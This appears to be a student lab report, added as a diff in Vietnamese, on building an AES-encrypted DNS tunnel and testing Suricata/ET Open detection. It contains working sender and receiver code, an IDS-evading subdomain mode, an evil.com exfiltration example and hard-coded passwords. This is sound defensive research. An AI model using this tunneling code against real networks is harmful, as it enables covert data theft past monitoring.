@@ -1,0 +1,656 @@
+╔══════════════════════════════════════════════════════════════════╗
+║  XAY DUNG HE THONG DNS TUNNELING VA DANH GIA                   ║
+║  KHA NANG PHAT HIEN CUA IDS                                    ║
+║  (Suricata + ET Open Ruleset)                                   ║
+╚══════════════════════════════════════════════════════════════════╝
+
+================================================================
+  PHAN 1: LY THUYET NEN TANG
+================================================================
+
+1.1  DNS TUNNELING LA GI?
+--------------------------
+DNS Tunneling la ky thuat an giau du lieu trong cac goi DNS
+(Domain Name System) — giao thuc duoc firewall cho phep gan nhu
+moi noi vi no can thiet de phan giai ten mien.
+
+Ke tan cong loi dung dieu nay: thay vi gui "example.com",
+chung gui "dGhpcyBpcyBzZWNyZXQ=.evil.com" — data bi danh cap
+nam ngay trong ten mien.
+
+Vi firewall thuong khong chan DNS (port 53), ky thuat nay co the
+vuot qua hau het cac lop bao ve mang truyen thong.
+
+1.2  COVERT CHANNEL (KENH BI MAT)
+-----------------------------------
+La kenh truyen thong bi mat, su dung giao thuc hop phap (DNS)
+de chuyen du lieu ma khong bi phat hien. Co 2 loai chinh:
+  - Storage Channel: data nam trong NOI DUNG goi tin
+    (vd: subdomain, TXT record)
+
+1.3  IDS (INTRUSION DETECTION SYSTEM)
+--------------------------------------
+He thong phat hien xam nhap — giam sat traffic mang va so sanh
+voi cac rule (luat) de phat hien hanh vi dang ngo.
+
+Suricata: IDS/IPS ma nguon mo, hieu nang cao, ho tro multi-thread.
+Phien ban su dung: Suricata 8.0.8 RELEASE
+
+ET Open Ruleset: Bo rule cua Emerging Threats, mien phi va duoc
+cap nhat thuong xuyen. So luong rule thay doi theo ban cap nhat.
+
+1.4  AES-256-GCM
+------------------
+- AES (Advanced Encryption Standard): chuan ma hoa doi xung NIST
+- 256-bit key: muc bao mat cao nhat cua AES
+- GCM (Galois/Counter Mode): vua ma hoa vua xac thuc (AEAD)
+  + Nonce: 12 bytes (random, khong lap lai)
+  + Auth Tag: 16 bytes (dam bao toan ven du lieu)
+  + Neu 1 bit bi sua → giai ma that bai hoan toan
+
+1.5  RFC 1035 — CHUAN DNS
+---------------------------
+RFC 1035 dinh nghia format goi tin DNS:
+
+  +--+--+--+--+--+--+--+--+--+--+--+
+  |         Header (12 bytes)        |
+  +--+--+--+--+--+--+--+--+--+--+--+
+  |       Question Section           |
+  +--+--+--+--+--+--+--+--+--+--+--+
+  |       Answer Section             |
+  +--+--+--+--+--+--+--+--+--+--+--+
+
+  Header (12 bytes):
+    - Transaction ID (2 bytes): dinh danh query/response
+    - Flags (2 bytes): 0x0100 = Standard Query, RD=1
+    - QDCOUNT (2 bytes): so cau hoi (=1)
+    - ANCOUNT (2 bytes): so cau tra loi (=0 trong query)
+    - NSCOUNT (2 bytes): = 0
+    - ARCOUNT (2 bytes): = 0
+
+  Question Section:
+    - QNAME: ten mien dang label encoding
+      Vi du: "www.google.com" →
+        [3]www[6]google[3]com[0]
+        03 77 77 77 06 67 6F 6F 67 6C 65 03 63 6F 6D 00
+    - QTYPE (2 bytes): 1=A, 16=TXT
+    - QCLASS (2 bytes): 1=IN (Internet)
+
+
+================================================================
+  PHAN 2: KIEN TRUC HE THONG
+================================================================
+
+2.1  SO DO TONG QUAN
+---------------------
+
+  ┌──────────┐    DNS Query (UDP)    ┌──────────────────┐
+  │  CLIENT  │ ───────────────────→  │     VPS          │
+  │ (Windows)│                       │ ┌──────────────┐ │
+  │          │   ← DNS Response ──   │ │ DNS Receiver │ │
+  │ send.bat │                       │ │ (port 53,    │ │
+  │   hoac   │                       │ │  5353)       │ │
+  │ run_test │                       │ └──────┬───────┘ │
+  │  .bat    │                       │        │         │
+  └──────────┘                       │   ┌────▼─────┐   │
+                                     │   │ received/│   │
+      ┌──────────┐                   │   │ *.txt    │   │
+      │ SURICATA │◄── mirror ───     │   └──────────┘   │
+      │   IDS    │   traffic         │                   │
+      │ ET Open  │                   │ ┌──────────────┐ │
+      │ 69559    │                   │ │  Dashboard   │ │
+      │ rules    │                   │ │  (port 8080) │ │
+      └──────────┘                   │ └──────────────┘ │
+                                     └──────────────────┘
+                                      IP: 157.66.219.8
+
+2.2  THANH PHAN
+----------------
+  a) Client (may gui):
+     - dns_sender.py: code Python, tu dong goi DNS theo RFC 1035
+     - 2 mode gui: Blatant va Subdomain
+     - Ma hoa AES-256-GCM truoc khi gui
+
+  b) VPS (may nhan):
+     - dns_receiver.py: DNS server tu viet, lang nghe port 53/5353
+     - Parse DNS query, trich xuat data, giai ma AES-256-GCM
+     - Luu ket qua vao thu muc received/
+
+  c) Suricata IDS:
+     - Chay tren VPS, phan tich moi goi mang qua interface eth0
+     - Su dung ET Open ruleset (tieu chuan quoc te)
+     - Ghi log vao eve.json (JSON format)
+
+  d) Dashboard:
+     - Flask web app tren port 8080
+     - Hien thi log Suricata realtime
+     - Hien thi data nhan duoc tu 2 mode
+     - Co xac thuc bang password
+
+
+================================================================
+  PHAN 3: CHI TIET 2 KY THUAT DNS TUNNELING
+================================================================
+
+3.1  MODE 1: BLATANT (de bi phat hien)
+-----------------------------------------
+
+Muc dich: Minh hoa ky thuat DNS tunnel CO BI IDS phat hien.
+
+Cach hoat dong:
+  1. Ma hoa plaintext bang AES-256-GCM
+  2. Base64 encode data da ma hoa
+  3. Gui TXT query den domain "tun.vpnoverdns.com"
+  4. Data nam trong subdomain dai bat thuong
+
+Goi DNS blatant gui di:
+
+  Buoc 1 — Handshake (trigger rule):
+    Query: TXT  tun.vpnoverdns.com
+    → Trung chinh xac rule ET Open sid:2018438
+
+  Buoc 2 — Data:
+    Query: TXT  <base64_data>.exfil.<session>.tun.vpnoverdns.com
+    Vi du: aWFvOWFpczJUOHJwTHM2aS9sVE1UK0JLO...exfil.3192.tun.vpnoverdns.com
+
+Dac diem de bi phat hien:
+  - Domain name rat dai (>100 ky tu)
+  - Chua ky tu base64 (entropy cao)
+  - TXT query (it dung trong traffic binh thuong)
+  - Domain "vpnoverdns" da bi danh dau trong rule quoc te
+
+Code tu dong goi DNS (dns_sender.py, dong 55-81):
+┌─────────────────────────────────────────────────────────┐
+│ def build_dns_query(domain, qtype=1, tx_id=None):       │
+│     if tx_id is None:                                    │
+│         tx_id = random.randint(0, 0xFFFF)                │
+│                                                          │
+│     # Header 12 bytes theo RFC 1035                      │
+│     header = struct.pack("!HHHHHH",                      │
+│         tx_id,     # Transaction ID                      │
+│         0x0100,    # Flags: standard query, RD=1         │
+│         1,         # Questions count                     │
+│         0, 0, 0)   # Answer, Authority, Additional       │
+│                                                          │
+│     # QNAME: label encoding                              │
+│     qname = b""                                          │
+│     for label in domain.split("."):                      │
+│         encoded = label.encode("ascii")                  │
+│         qname += bytes([len(encoded)]) + encoded         │
+│     qname += b"\x00"  # Root label                       │
+│                                                          │
+│     question = qname + struct.pack("!HH", qtype, 1)     │
+│     return header + question                             │
+└─────────────────────────────────────────────────────────┘
+
+Giai thich tung byte:
+  struct.pack("!HHHHHH", ...)
+  - "!" = network byte order (big-endian)
+  - "H" = unsigned short (2 bytes)
+  - tx_id  = 2 bytes: Transaction ID (random)
+  - 0x0100 = 2 bytes: Flags
+      0000 0001 0000 0000
+      QR=0 (query), Opcode=0 (standard), RD=1 (recursion desired)
+  - 1 = QDCOUNT (1 cau hoi)
+  - 0,0,0 = ANCOUNT, NSCOUNT, ARCOUNT
+
+  Label encoding: "tun.vpnoverdns.com"
+  → [3]tun [10]vpnoverdns [3]com [0]
+  → 03 74 75 6E 0A 76 70 6E 6F 76 65 72 64 6E 73 03 63 6F 6D 00
+
+
+3.2  MODE 2: SUBDOMAIN (ket qua lan thu)
+--------------------------------------
+
+Muc dich: Ghi nhan ket qua phat hien cua mode Subdomain trong lan thu.
+
+Cach hoat dong:
+  1. Ma hoa plaintext bang AES-256-GCM
+  2. Base32 encode data da ma hoa (chi dung a-z, 2-7 → hop le trong DNS)
+  3. Cat thanh nhieu chunk nho (50 ky tu moi chunk)
+  4. Gui A query (pho bien nhat) den domain "tun.local"
+  5. Moi query mang 1 chunk data trong subdomain
+
+Giao thuc truyen:
+  Goi 1 (START):  <tong_so_chunk_hex>.00.<session>.tun.local
+  Goi 2..N (DATA): <base32_chunk>.<seq_hex>.<session>.tun.local
+  Goi cuoi (END):  <crc32_hex>.<N+1_hex>.<session>.tun.local
+
+Vi du cu the (gui "Hello World"):
+  Plaintext: "Hello World" (11 bytes)
+  → AES-256-GCM → encrypted (39 bytes)
+  → Base32 → "giydcnrzg44..."
+  → Cat thanh 1 chunk (du lieu nho)
+
+  Query 1: 0001.00.a3f2.tun.local         (START: 1 chunk)
+  Query 2: giydcnrzg44tsmjz...02.01.a3f2.tun.local  (DATA)
+  Query 3: 5a075c32.02.a3f2.tun.local     (END: CRC32)
+
+Ket qua quan sat trong lan thu:
+  - Dung A query (pho bien, khong dang ngo)
+  - Domain "tun.local" khong khop rule ET Open tao alert trong lan thu
+  - Moi label chi 50 ky tu (< 63, hop le theo RFC)
+  - Base32 chi dung a-z va 2-7 (trong giong hostname binh thuong)
+  - Khong co tu khoa dac biet nhu "vpnoverdns", "tunnel", "exfil"
+
+Code gui subdomain (dns_sender.py, dong 165-224):
+┌─────────────────────────────────────────────────────────┐
+│ def send_subdomain(target, encrypted_data, session_id,  │
+│                    cfg, port=53):                        │
+│     sock = socket.socket(AF_INET, SOCK_DGRAM)           │
+│     encoded = b32_encode(encrypted_data)                 │
+│     chunks = [encoded[i:i+50]                            │
+│               for i in range(0, len(encoded), 50)]       │
+│     total = len(chunks)                                  │
+│                                                          │
+│     # START query                                        │
+│     domain = f"{total:04x}.00.{session_id}.tun.local"    │
+│     sock.sendto(build_dns_query(domain, qtype=1),        │
+│                 (target, port))                           │
+│                                                          │
+│     # DATA queries                                       │
+│     for i, chunk in enumerate(chunks):                   │
+│         seq = i + 1                                      │
+│         domain = f"{chunk}.{seq:02x}.{session_id}"       │
+│                  f".tun.local"                            │
+│         sock.sendto(build_dns_query(domain, qtype=1),    │
+│                     (target, port))                       │
+│                                                          │
+│     # END query voi CRC32                                │
+│     crc = binascii.crc32(encrypted_data) & 0xFFFFFFFF    │
+│     domain = f"{crc:08x}.{total+1:02x}.{session_id}"     │
+│              f".tun.local"                                │
+│     sock.sendto(build_dns_query(domain, qtype=1),        │
+│                 (target, port))                           │
+└─────────────────────────────────────────────────────────┘
+
+
+================================================================
+  PHAN 4: MA HOA AES-256-GCM
+================================================================
+
+4.1  QUY TRINH MA HOA
+-----------------------
+
+  Plaintext ("Hello")
+      │
+      ▼
+  SHA-256(passphrase) → 32-byte key
+      │
+      ▼
+  Random nonce (12 bytes)
+      │
+      ▼
+  AES-256-GCM encrypt
+      │
+      ├── Ciphertext (do dai = plaintext)
+      └── Auth Tag (16 bytes)
+      │
+      ▼
+  Output = nonce(12) + ciphertext + tag(16)
+  Tong: plaintext_size + 28 bytes
+
+Code (dns_sender.py, dong 40-48):
+┌─────────────────────────────────────────────────────────┐
+│ def derive_key(passphrase):                              │
+│     return sha256(passphrase.encode("utf-8")).digest()    │
+│     # "MyS3cretK3y!2024" → 32 bytes key                 │
+│                                                          │
+│ def encrypt(plaintext, passphrase):                      │
+│     key = derive_key(passphrase)                         │
+│     nonce = os.urandom(12)        # 12 bytes random      │
+│     cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)     │
+│     ct, tag = cipher.encrypt_and_digest(plaintext)       │
+│     return nonce + ct + tag                              │
+│     # 12 + len(plaintext) + 16 = tong output             │
+└─────────────────────────────────────────────────────────┘
+
+4.2  QUY TRINH GIAI MA (tren VPS)
+-----------------------------------
+
+Code (dns_receiver.py):
+┌─────────────────────────────────────────────────────────┐
+│ def decrypt(blob, passphrase):                           │
+│     key = derive_key(passphrase)                         │
+│     nonce = blob[:12]           # 12 bytes dau           │
+│     ct    = blob[12:-16]        # phan giua               │
+│     tag   = blob[-16:]          # 16 bytes cuoi           │
+│     cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)     │
+│     return cipher.decrypt_and_verify(ct, tag)            │
+│     # Neu tag sai → ValueError → giai ma that bai        │
+└─────────────────────────────────────────────────────────┘
+
+
+================================================================
+  PHAN 5: DNS RECEIVER (VPS SERVER)
+================================================================
+
+5.1  TU VIET DNS SERVER BANG RAW UDP SOCKET
+---------------------------------------------
+
+KHONG dung thu vien DNS nao (khong dnslib, khong scapy).
+Tu parse DNS query va tu xay DNS response theo RFC 1035.
+
+Code parse DNS query (dns_receiver.py):
+┌─────────────────────────────────────────────────────────┐
+│ def parse_dns_query(data):                               │
+│     tx_id = struct.unpack("!H", data[0:2])[0]           │
+│     qdcount = struct.unpack("!H", data[4:6])[0]         │
+│                                                          │
+│     # Parse QNAME (label encoding)                       │
+│     offset = 12                                          │
+│     labels = []                                          │
+│     while offset < len(data):                            │
+│         length = data[offset]                            │
+│         if length == 0:                                  │
+│             break                                        │
+│         offset += 1                                      │
+│         label = data[offset:offset+length]               │
+│               .decode("ascii")                           │
+│         labels.append(label)                             │
+│         offset += length                                 │
+│                                                          │
+│     qtype = struct.unpack("!H", data[offset:offset+2])  │
+│     domain = ".".join(labels)                            │
+│     return {"tx_id": tx_id, "domain": domain,            │
+│             "labels": labels, "qtype": qtype}            │
+└─────────────────────────────────────────────────────────┘
+
+Code xay DNS response:
+┌─────────────────────────────────────────────────────────┐
+│ def build_dns_response(query_data, tx_id, ip="127.0.0.1"):│
+│     flags = 0x8180  # Response, No error, RA             │
+│     header = struct.pack("!HHHHHH",                      │
+│         tx_id, flags,                                    │
+│         1,    # Questions                                │
+│         1,    # Answers                                  │
+│         0, 0) # Authority, Additional                    │
+│                                                          │
+│     # Copy question section tu query                     │
+│     question = query_data[12:end_of_question]            │
+│                                                          │
+│     # Answer: pointer 0xC00C + A record                  │
+│     answer = struct.pack("!H", 0xC00C)  # Name pointer   │
+│     answer += struct.pack("!HHI", 1, 1, 60) # A, IN, TTL│
+│     answer += struct.pack("!H", 4)      # RDLENGTH       │
+│     answer += socket.inet_aton(ip)       # IP             │
+│                                                          │
+│     return header + question + answer                    │
+└─────────────────────────────────────────────────────────┘
+
+5.2  GIAO THUC SUBDOMAIN REASSEMBLY
+--------------------------------------
+Receiver ghep cac chunk lai theo thu tu seq:
+  1. Nhan START → biet tong so chunk
+  2. Nhan DATA (seq 01, 02, ...) → luu vao dict theo seq
+  3. Nhan END → kiem tra CRC32, ghep base32, decode, giai ma AES
+  4. Neu thieu chunk → bao loi
+  5. Neu CRC32 sai → bao loi
+  6. Neu AES tag sai → bao loi
+
+
+================================================================
+  PHAN 6: SURICATA IDS VA ET OPEN
+================================================================
+
+6.1  CAU HINH SURICATA
+------------------------
+  Phien ban: Suricata 8.0.8 RELEASE
+  Interface: eth0
+  Rules: ET Open, cap nhat bang suricata-update
+  So luong rule thay doi theo ban cap nhat
+
+  Lenh khoi dong:
+  suricata -D -c /etc/suricata/suricata.yaml \
+    --set app-layer.protocols.mdns.enabled=no \
+    --set "app-layer.protocols.dns.udp.detection-ports.dp=53, 5353" \
+    -i eth0
+
+  HOME_NET (cac IP duoc giam sat):
+  [192.168.0.0/16, 10.0.0.0/8, 172.16.0.0/12,
+   157.66.219.0/24, 118.71.0.0/16, 113.0.0.0/8,
+   14.0.0.0/8, 42.0.0.0/8, ...]
+
+6.2  RULE PHAT HIEN DNS TUNNEL (sid:2018438)
+----------------------------------------------
+Day la rule CO SAN trong ET Open, KHONG PHAI tu viet:
+
+┌─────────────────────────────────────────────────────────┐
+│ alert dns $HOME_NET any -> any any (                     │
+│   msg:"ET DNS DNS Query for vpnoverdns                   │
+│        - indicates DNS tunnelling";                      │
+│   dns.query;                                             │
+│   content:"tun.vpnoverdns.com";                          │
+│   startswith;                                            │
+│   fast_pattern;                                          │
+│   nocase;                                                │
+│   endswith;                                              │
+│   reference:url,osint.bambenekconsulting.com/manual/     │
+│             vpnoverdns.txt;                               │
+│   classtype:bad-unknown;                                 │
+│   sid:2018438; rev:7;                                    │
+│   metadata:created_at 2014_05_02,                        │
+│            confidence Medium,                             │
+│            signature_severity Minor,                      │
+│            updated_at 2024_04_13;                         │
+│ )                                                        │
+└─────────────────────────────────────────────────────────┘
+
+Phan tich rule:
+  - alert dns: chi ap dung cho traffic DNS
+  - $HOME_NET any -> any any: tu mang noi bo di bat ky dau
+  - dns.query: kiem tra noi dung DNS query
+  - content:"tun.vpnoverdns.com": tim chuoi nay
+  - startswith + endswith: domain PHAI CHINH XAC la
+    "tun.vpnoverdns.com" (khong phai subdomain cua no)
+  - sid:2018438: ma dinh danh cua rule (tieu chuan quoc te)
+  - created_at 2014: rule da ton tai tu 2014
+
+6.3  TAI SAO BLATANT BI BAT?
+------------------------------
+  Query handshake: TXT tun.vpnoverdns.com
+  → Trung content "tun.vpnoverdns.com"
+  → Trung startswith + endswith (domain chinh xac)
+  → Trung dns.query (la DNS query)
+  → Suricata tao ALERT
+
+6.4  KET QUA SURICATA VOI SUBDOMAIN
+---------------------------------
+  Query: A xxxx.01.a3f2.tun.local
+  → Domain la "tun.local", KHONG PHAI "tun.vpnoverdns.com"
+  → Khong tao alert trong lan thu voi ruleset/cau hinh nay
+  → Suricata chi ghi DNS event binh thuong, KHONG tao ALERT
+
+  Ket qua nay chi ap dung cho ruleset va cau hinh trong lan thu;
+  khong du de ket luan IDS/ruleset khac cung bo sot traffic nay.
+
+
+================================================================
+  PHAN 7: DASHBOARD GIAM SAT
+================================================================
+
+7.1  CONG NGHE
+---------------
+  - Flask (Python web framework)
+  - Frontend: HTML/CSS/JS thuan (khong framework)
+  - Realtime: polling moi 2 giay qua API /api/data
+  - Xac thuc: session-based login
+
+7.2  TINH NANG
+---------------
+  - Suricata Log realtime: doc incremental tu eve.json
+    + Hien thi moi nhat len tren (reversed)
+    + Loc bo stats/flow/http/fileinfo/tls (nhieu nhieu)
+    + Nut Pause/Live de dung xem log
+    + Hien thi theo dinh dang:
+      [timestamp] [TYPE] src_ip -> dst_ip | info
+
+  - 2 bang du lieu: Blatant va Subdomain
+    + Phan trang voi nut < > (5 dong/trang)
+    + Click vao dong de xem chi tiet:
+      thoi gian, nguon, noi dung, kich thuoc,
+      loai ma hoa, DNS domain, Suricata bat hay khong
+
+  - Loc theo ngay: chon ngay bat ky, nut Now ve hom nay
+
+  - 2 mat khau:
+    + Poptech@123: quan tri
+    + Admin@123: xem (cho nhom/giang vien)
+
+7.3  DOC LOG INCREMENTAL (tranh mat du lieu)
+-----------------------------------------------
+┌─────────────────────────────────────────────────────────┐
+│ _log_cache = []                                          │
+│ _log_offset = 0                                          │
+│                                                          │
+│ def get_suricata_log():                                  │
+│     global _log_cache, _log_offset                       │
+│     file_size = os.path.getsize(SURICATA_EVE)            │
+│     if file_size < _log_offset:  # file bi rotate        │
+│         _log_offset = 0                                  │
+│         _log_cache.clear()                               │
+│     with open(SURICATA_EVE, "r") as f:                   │
+│         f.seek(_log_offset)   # doc tu vi tri cu         │
+│         new_lines = f.readlines()                        │
+│         _log_offset = f.tell()  # luu vi tri moi         │
+│     # Parse va them vao cache                            │
+│     for line in new_lines:                               │
+│         evt = json.loads(line)                            │
+│         # Loc bo noise (stats, flow, http, ...)          │
+│         # Format thanh summary                           │
+│         _log_cache.append(summary)                       │
+│     return _log_cache[-200:]                             │
+└─────────────────────────────────────────────────────────┘
+
+
+================================================================
+  PHAN 8: KET QUA THUC NGHIEM
+================================================================
+
+8.1  MODE BLATANT — BI PHAT HIEN
+-----------------------------------
+  Client gui: "test blatant"
+
+  Suricata eve.json ghi nhan:
+  {
+    "event_type": "alert",
+    "alert": {
+      "signature": "ET DNS DNS Query for vpnoverdns
+                    - indicates DNS tunnelling",
+      "signature_id": 2018438,
+      "category": "Potentially Bad Traffic",
+      "severity": 2
+    },
+    "dns": {
+      "queries": [{
+        "rrname": "tun.vpnoverdns.com",
+        "rrtype": "TXT"
+      }]
+    }
+  }
+
+  → Suricata DA TAO ALERT
+  → Dashboard hien ALERT trong Suricata Log
+  → Data van duoc giai ma thanh cong (IDS chi phat hien, khong chan)
+
+8.2  MODE SUBDOMAIN — BYPASS
+-------------------------------
+  Client gui: "test subdomain"
+
+  Suricata eve.json chi ghi:
+  {
+    "event_type": "dns",    ← chi la DNS event, KHONG phai alert
+    "dns": {
+      "queries": [{
+        "rrname": "giydcnrzg44....01.6cc2.tun.local",
+        "rrtype": "A"
+      }]
+    }
+  }
+
+  → Suricata KHONG tao ALERT
+  → Chi ghi nhan DNS query binh thuong
+  → Data van duoc giai ma thanh cong
+  → Khong co alert trong lan thu voi ruleset/cau hinh nay
+
+8.3  BANG SO SANH
+-------------------
+  ┌──────────────┬──────────────────┬───────────────────┐
+  │              │  BLATANT         │  SUBDOMAIN        │
+  ├──────────────┼──────────────────┼───────────────────┤
+  │ Query type   │ TXT (16)         │ A (1)             │
+  │ Domain       │ tun.vpnoverdns   │ tun.local         │
+  │              │ .com             │                   │
+  │ Encoding     │ Base64           │ Base32            │
+  │ Label length │ Dai (>60 chars)  │ 50 chars          │
+  │ Suricata     │ ALERT            │ Khong alert       │
+  │ ET Open rule │ sid:2018438      │ Khong match       │
+  │ Phat hien    │ CO               │ KHONG             │
+  │ Data nhan    │ Thanh cong       │ Thanh cong        │
+  │ Ma hoa       │ AES-256-GCM     │ AES-256-GCM       │
+  └──────────────┴──────────────────┴───────────────────┘
+
+
+================================================================
+  PHAN 9: CAU TRUC FILE DU AN
+================================================================
+
+  PJ-Network/
+  ├── client/
+  │   └── dns_sender.py        # Client gui DNS tunnel
+  ├── server/
+  │   ├── dns_receiver.py      # VPS nhan va giai ma
+  │   └── dashboard.py         # Web dashboard Flask
+  ├── config.ini               # Cau hinh chung (IP, PSK, port)
+  ├── send.bat                 # Launcher cho Windows (can Python)
+  ├── run_test.bat             # Launcher tu cai Python
+  ├── dns_tunnel_test.ps1      # Standalone sender (PowerShell)
+  └── HUONG_DAN_NHOM.txt       # Huong dan cho nhom
+
+  Tren VPS (157.66.219.8):
+  /opt/covert-channel/
+  ├── server/
+  │   ├── dns_receiver.py      # Dang chay tren port 53 va 5353
+  │   └── dashboard.py         # Dang chay tren port 8080
+  └── received/
+      ├── blatant_*.txt        # Data nhan tu mode blatant
+      └── subdomain_*.txt      # Data nhan tu mode subdomain
+
+  Suricata:
+  /etc/suricata/suricata.yaml         # Config chinh
+  /var/lib/suricata/rules/            # ET Open rules
+  /var/log/suricata/eve.json          # Log JSON (dashboard doc)
+  /var/log/suricata/fast.log          # Log nhanh
+  /var/log/suricata/stats.log         # Thong ke
+
+
+================================================================
+  PHAN 10: KET LUAN
+================================================================
+
+10.1  NHUNG GI DA LAM DUOC
+-----------------------------
+  ✓ Tu viet DNS packet builder/parser theo RFC 1035
+    (khong dung thu vien DNS)
+  ✓ Xay dung 2 ky thuat DNS tunneling:
+    - Blatant: de bi phat hien (chung minh IDS hoat dong)
+    - Subdomain: khong tao alert trong lan thu voi cau hinh nay
+  ✓ Ma hoa du lieu bang AES-256-GCM (tieu chuan NIST)
+  ✓ Trien khai Suricata 8.0.8 voi ET Open ruleset
+  ✓ Xay dung Dashboard giam sat realtime
+  ✓ He thong hoat dong tu dau den cuoi (end-to-end)
+
+10.2  DANH GIA
+----------------
+  - Signature-based IDS (nhu Suricata + ET Open) CHI phat hien
+    duoc nhung pattern da biet truoc.
+  - Ket qua phu thuoc vao ruleset, cau hinh va traffic cu the; khong suy rong tu mot lan thu.
+  - Can ket hop them: anomaly-based detection, DNS analytics,
+    machine learning de phat hien DNS tunnel chua biet.
+
+10.3  HUONG PHAT TRIEN
+------------------------
+  - Test tren nhieu IDS khac (Snort, Sophos XG)
+  - Phan tich Wireshark chi tiet
+  - So sanh voi cac tool DNS tunnel khac (iodine, dnscat2)
+================================================================
